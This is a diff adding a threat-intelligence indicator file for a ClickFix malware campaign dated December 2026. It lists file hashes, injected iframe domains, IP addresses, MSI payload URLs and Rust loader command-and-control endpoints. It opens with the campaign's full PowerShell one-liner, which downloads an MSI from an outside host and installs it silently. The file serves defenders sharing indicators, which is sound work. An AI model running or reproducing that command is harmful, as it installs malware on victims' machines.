@@ -1,0 +1,55 @@
+December 14 - 20 2026
+
+Clickfix
+```
+$f="$env:TEMP\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi";iwr "https://3trues.com/x" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit
+```
+
+File Details
+```
+File Name: AppSync.exe
+File Size: 249856 bytes
+File Type: PE32+ executable (GUI) x86-64, for MS Windows, 6 sections
+MD5: 023c7669b1e9410b44880d8758b8ad58
+SHA1: 32e781c1a53a9d2e82566bc6ae348e8fd9ee436c
+SHA256: 692737d12e55f06e24b990baeb76212b174977ad7c06df60624a7b40c1f5af68
+```
+
+Iframe Sources
+```
+https://fyzport.com/?v=
+https://infinityottiptv.com/?v=
+https://infinityottiptv.com/land.php?bar=
+https://myteamtasks.com/?v=
+https://myteamtasks.com/land.php?bar=
+fyzport.com
+infinityottiptv.com
+myteamtasks.com
+154.83.186.42
+51.38.123.251
+89.116.243.250
+```
+
+MSI Payload
+```
+https://1trues.com/x
+https://3trues.com/x
+1trues.com
+3trues.com
+155.138.200.22
+```
+
+Rust Loader Payload
+```
+b5cc99367c4650500097e801018d8fee5f4920b9e595f48c5e4349383d926d4d
+692737d12e55f06e24b990baeb76212b174977ad7c06df60624a7b40c1f5af68
+```
+
+Rust Loader C2
+```
+https://1trues.com/beacon?
+https://3trues.com/beacon?
+1trues.com
+3trues.com
+155.138.200.22
+```
